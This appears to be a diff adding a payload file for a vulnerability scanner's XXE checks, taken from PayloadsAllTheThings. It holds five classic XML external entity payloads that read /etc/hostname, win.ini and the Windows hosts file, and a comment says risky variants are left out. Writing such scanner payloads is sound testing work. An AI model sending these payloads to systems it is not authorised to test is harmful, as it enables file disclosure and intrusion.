@@ -1,0 +1,8 @@
+# family: xxe.classic
+# source: PayloadsAllTheThings/XXE Injection/Files/Classic XXE - etc passwd.xml
+# signal: echo | risk: P | 只读固定短文件；不使用 Billion Laugh / OOB / 写文件
+<?xml version="1.0"?><!DOCTYPE foo [<!ENTITY xxe SYSTEM "file:///etc/hostname">]><foo>&xxe;</foo>
+<?xml version="1.0"?><!DOCTYPE foo [<!ENTITY xxe SYSTEM "file:///C:/Windows/win.ini">]><foo>&xxe;</foo>
+<?xml version="1.0"?><!DOCTYPE foo [<!ENTITY xxe SYSTEM "file:///C:/Windows/System32/drivers/etc/hosts">]><foo>&xxe;</foo>
+<?xml version="1.0"?><!DOCTYPE foo [<!ENTITY xxe SYSTEM "file:///etc/hostname">]><foo attr="&xxe;"/>
+<?xml version="1.0"?><!DOCTYPE foo [<!ENTITY xxe SYSTEM "file:///C:/Windows/win.ini">]><foo attr="&xxe;"/>
